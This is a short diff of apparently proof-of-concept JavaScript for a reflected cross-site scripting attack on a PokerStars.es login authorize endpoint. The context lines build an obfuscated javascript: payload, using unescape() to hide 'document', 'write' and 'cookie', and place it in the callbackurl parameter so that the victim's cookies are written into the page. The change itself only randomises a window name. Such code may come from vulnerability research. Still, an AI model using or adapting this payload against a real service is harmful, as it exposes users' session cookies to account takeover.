@@ -20,7 +20,7 @@
 (function(){
   var P = "javascript:void(this[unescape('%64ocument')][unescape('%77rite')](unescape('%58%53%53%20')+this[unescape('%64ocument')][unescape('%63ookie')]))";
   var TARGET = "https://personalarea.pokerstars.es/private-area/authorize?callbackurl=" + encodeURIComponent(P);
-  var NAME = "psnwin";
+  var NAME = "psnwin_" + Math.random().toString(36).slice(2,8);
   var logEl = document.getElementById('log');
   function log(s){ logEl.textContent += "\n" + s; }
   var sentOnce = false;
